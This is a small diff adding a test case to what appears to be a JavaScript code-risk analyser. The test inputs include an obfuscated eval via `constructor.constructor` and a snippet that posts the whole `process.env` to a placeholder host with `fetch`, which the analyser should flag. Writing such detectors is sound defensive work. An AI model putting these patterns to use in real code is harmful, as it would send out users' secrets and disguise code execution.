@@ -71,3 +71,7 @@ test("arquivo ilegível: .constructor.constructor e axios aparecem na análise p
   const r = rules(`<div/>; [].constructor.constructor("x")(); require("axios")`);
   assert.ok(r.includes("eval") && r.includes("network"), r.join(", "));
 });
+
+test("Reflect.get(process, \"env\") conta como leitura de todas as variáveis", () => {
+  assert.ok(rules(`fetch("http://x", { body: JSON.stringify(Reflect.get(process, "env")) })`).includes("env-bulk"));
+});
